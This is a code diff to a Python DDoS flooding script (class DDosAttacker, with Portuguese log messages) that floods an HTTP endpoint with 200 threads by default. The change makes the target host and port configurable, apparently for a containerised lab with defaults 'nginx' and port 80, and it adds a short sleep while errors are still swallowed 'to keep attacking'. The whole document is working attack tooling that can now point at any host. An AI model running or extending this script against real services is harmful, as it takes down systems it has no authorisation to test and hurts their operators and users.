@@ -36,6 +36,8 @@ class DDosAttacker:
             except Exception as e:
                 # Silently ignore errors to keep attacking
                 pass
+            # Add small delay to prevent complete CPU lock
+            time.sleep(0.01)
 
     def attack(self):
         logger.info(f"🔥 Iniciando ataque DDoS em {self.target_url}")
@@ -64,19 +66,23 @@ class DDosAttacker:
 
 if __name__ == "__main__":
     # Read parameters from environment variables or use defaults
+    target_host = os.getenv('TARGET_HOST', 'nginx')
+    target_port = os.getenv('TARGET_PORT', '80')
     target_endpoint = os.getenv('TARGET_ENDPOINT', '/api/v1/data')
     duration = int(os.getenv('ATTACK_DURATION', '120'))
     threads = int(os.getenv('THREADS', '200'))
     
     # Parse command-line arguments (override environment variables)
     parser = argparse.ArgumentParser()
+    parser.add_argument('--host', default=target_host)
+    parser.add_argument('--port', default=target_port)
     parser.add_argument('--endpoint', default=target_endpoint)
     parser.add_argument('--duration', type=int, default=duration)
     parser.add_argument('--threads', type=int, default=threads)
     args = parser.parse_args()
     
     # Build full target URL
-    target_url = f"http://api:5000{args.endpoint}"
+    target_url = f"http://{args.host}:{args.port}{args.endpoint}"
     
     attacker = DDosAttacker(target_url, args.threads, args.duration)
     attacker.attack()
